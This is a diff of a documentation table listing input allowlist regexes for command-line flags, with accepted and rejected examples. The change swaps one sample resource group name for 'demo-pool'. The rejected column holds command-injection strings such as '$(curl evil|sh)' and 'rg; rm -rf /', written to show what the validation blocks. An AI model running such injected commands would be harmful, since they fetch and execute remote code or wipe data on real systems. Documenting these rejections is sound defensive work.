@@ -95,7 +95,7 @@ side effects.
 | Input              | Allowlist                     | Examples accepted                              | Examples rejected                       |
 | ------------------ | ----------------------------- | ---------------------------------------------- | --------------------------------------- |
 | `--host`           | `^[A-Za-z0-9._-]+$`           | `local`, `demo`, `vm.example`                  | `x;reboot`, `$(curl evil|sh)`           |
-| `--resource-group` | `^[A-Za-z0-9._()-]+$`         | `rysweet-linux-vm-pool`, `my_rg(prod)`         | `rg; rm -rf /`                          |
+| `--resource-group` | `^[A-Za-z0-9._()-]+$`         | `demo-pool`, `my_rg(prod)`                     | `rg; rm -rf /`                          |
 | `--group`          | `^[A-Za-z0-9._ -]+$`          | `amplihack`, `"amplihack fleet"`               | `a","evil":"`                           |
 | `--phone`          | `^\+[1-9][0-9]{7,14}$`        | `+15551234567`                                 | `15551234567` (no `+`), `+1 555; id`    |
 
